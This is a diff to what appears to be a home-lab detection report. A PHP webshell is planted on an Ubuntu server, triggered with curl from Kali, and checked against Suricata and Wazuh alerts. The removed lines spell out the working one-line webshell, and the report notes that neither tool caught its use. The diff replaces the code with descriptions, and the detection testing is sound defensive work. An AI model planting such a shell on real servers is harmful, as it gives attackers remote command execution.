@@ -142,8 +142,8 @@ Result: 8,227 HTTP requests in 41 s, 8 findings reported by nikto.
 
 ```bash
 # on Ubuntu, 14:59:12 (simulated upload), then an edit 8 s later
-echo '<?php system($_GET["cmd"]); ?>' | sudo tee /var/www/html/shell.php
-echo '<?php /* edited */ system($_GET["c"]); ?>' | sudo tee -a /var/www/html/shell.php
+echo '<one-line PHP webshell: system() on GET param cmd>' | sudo tee /var/www/html/shell.php
+echo '<same webshell, param renamed to c>' | sudo tee -a /var/www/html/shell.php
 # from Kali, 14:59:22
 curl "http://192.168.56.10/shell.php?cmd=id"
 ```
@@ -165,7 +165,7 @@ Safety: PHP is not installed on the target, so nginx returned the file as a down
 **Not detected:**
 
 1. **The request `GET /shell.php?cmd=id` from Kali.** Suricata logged it as a normal `http` event with no signature match, and the nginx log is not read by Wazuh.
-2. **No content-based judgement.** FIM reports "a file was added", and rates a `.php` file containing `system($_GET[...])` exactly like any other new file (level 5).
+2. **No content-based judgement.** FIM reports "a file was added", and rates a `.php` file that runs shell commands from a URL parameter exactly like any other new file (level 5).
 
 ## Overall findings
 
